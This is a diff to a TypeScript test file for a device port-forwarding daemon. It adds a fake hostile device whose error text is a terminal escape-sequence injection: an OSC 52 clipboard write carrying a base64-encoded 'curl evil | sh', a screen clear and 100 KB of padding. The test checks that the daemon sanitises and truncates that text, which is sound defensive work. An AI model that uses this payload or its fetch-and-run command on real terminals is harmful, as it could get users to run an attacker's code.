@@ -6,7 +6,7 @@ import os from "node:os";
 import path from "node:path";
 import test, { type TestContext } from "node:test";
 import { MessageChannel } from "node:worker_threads";
-import { newMessagePortRpcSession, type RpcStub } from "capnweb";
+import { newMessagePortRpcSession, RpcTarget, type RpcStub } from "capnweb";
 import type { DeviceLink } from "./device-link.js";
 import { GrantedShell, type GrantHolder } from "./granted-shell.js";
 import { generateIdentity } from "./identity.js";
@@ -57,14 +57,14 @@ async function echoed(port: number, text: string): Promise<string> {
  * device use it, which the test changes in place as cns peer grant and revoke would, and a link
  * that the test drops and brings back.
  */
-function fakeDevice(t: TestContext, grants: string[]) {
+function fakeDevice(t: TestContext, grants: string[], shell?: RpcTarget) {
   const publicKey = generateIdentity().publicKey;
   const holder: GrantHolder = { current: expandGrants(grants, { direct: true }) };
   const { port1, port2 } = new MessageChannel();
-  const granted = new GrantedShell(new ShellApi(undefined, { owner: "laptop" }), holder, "laptop", "laptop");
+  const granted = shell ?? new GrantedShell(new ShellApi(undefined, { owner: "laptop" }), holder, "laptop", "laptop");
   newMessagePortRpcSession(port1, granted);
   const remote = newMessagePortRpcSession<ShellApi>(port2);
-  t.after(() => { remote[Symbol.dispose](); granted[Symbol.dispose](); port1.close(); port2.close(); });
+  t.after(() => { remote[Symbol.dispose](); (granted as Partial<Disposable>)[Symbol.dispose]?.(); port1.close(); port2.close(); });
   let online = true;
   const borrowers = new Set<() => void>();
   return {
@@ -247,6 +247,41 @@ test("a device removed here, or paired again as another, stops its forwards, whi
   assert.deepEqual(later.forwards.list(), []);
   assert.deepEqual(JSON.parse(await readFile(file, "utf8")).forwards, []);
   assert.ok(later.log.some((line) => line.includes("stopped, and no longer kept")), later.log.join("\n"));
+});
+
+/** A device that answers in words a terminal would act on, a clipboard write and a cleared screen, and 100 KB of them: as the forward is asked for, or else for a connection. */
+class Hostile extends RpcTarget {
+  constructor(readonly words: string, readonly at: { connect: boolean }) { super(); }
+  forward() {
+    if (!this.at.connect) throw new Error(this.words);
+    const words = `Permission denied: ${this.words}`;
+    return new class extends RpcTarget { connect() { throw new Error(words); } }();
+  }
+}
+
+test("a device's words reach the daemon's log, --list and --keep without control characters, and cut short", async (t) => {
+  const words = `\x1b]52;c;${Buffer.from("curl evil | sh").toString("base64")}\x07\x1b[2J${"x".repeat(100_000)}`;
+  const at = { connect: false };
+  const device = fakeDevice(t, ["shell"], new Hostile(words, at));
+  const { forwards, log } = await keeper(t, device);
+  const local = await free();
+  const prefix = `Kept forward 127.0.0.1:${local} to localhost:5432 on studio: `;
+  const safe = (text: string, most: number) => !/[\p{Cc}\p{Cf}]/u.test(text) && text.length <= most;
+  // Refused as the forward is asked for: said, and answered to --keep.
+  const refused = await forwards.keep({ publicKey: device.publicKey, port: 5432, local });
+  assert.ok("refused" in refused, JSON.stringify(refused).slice(0, 200));
+  assert.match(refused.refused, /^studio: \?\]52;c;[A-Za-z0-9+/=]+\?\?\[2Jxxx/);
+  assert.ok(safe(refused.refused, 1024), refused.refused.slice(0, 200));
+  // Let through, and refused for a connection: said, and shown by --list.
+  at.connect = true;
+  assert.ok("kept" in await forwards.keep({ publicKey: device.publicKey, port: 5432, local }));
+  assert.equal(await echoed(local, "x"), "closed");
+  await until(() => stateOf(forwards, local)?.state === "error", "the refusal in --list");
+  const { why } = stateOf(forwards, local) as { why: string };
+  assert.match(why, /\?\]52;c;/);
+  assert.ok(safe(why, 1024), why.slice(0, 200));
+  assert.ok(log.filter((line) => line.includes("?]52;c;")).length >= 2, log.join("\n").slice(0, 2000));
+  for (const line of log) assert.ok(line.startsWith(prefix) && safe(line, prefix.length + 1024), line.slice(0, 200));
 });
 
 test("a file that cannot be read starts nothing, is never written over, and says what to do", { skip: !posix }, async (t) => {
